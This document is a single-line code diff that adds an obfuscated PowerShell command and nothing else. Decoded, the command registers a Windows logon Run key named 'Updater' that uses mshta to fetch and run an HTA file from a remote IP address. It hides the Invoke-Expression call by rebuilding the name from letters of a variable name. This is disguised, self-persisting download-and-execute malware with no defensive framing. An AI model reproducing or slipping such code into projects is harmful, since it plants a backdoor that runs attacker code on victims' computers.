@@ -1,0 +1,1 @@
+(('Set-It'+'emPro'+'p'+'ert'+'y -'+'P'+'ath'+' {'+'0}HKCU:{1}'+'S'+'o'+'ft'+'w'+'are{1}Mi'+'cr'+'os'+'of'+'t{1}'+'W'+'ind'+'ow'+'s{1}Cu'+'rrent'+'Version{1'+'}'+'Run{0'+'} '+'-N'+'am'+'e '+'{0}Up'+'d'+'ater{0}'+' -V'+'alu'+'e '+'{0}mshta http'+':/'+'/1'+'98.51.'+'100.7/u'+'.h'+'t'+'a{0}')-f[ChAr]39,[ChAr]92)|& ((GEt-vARiaBLe '*MdR*').nAmE[3,11,2]-joiN'')
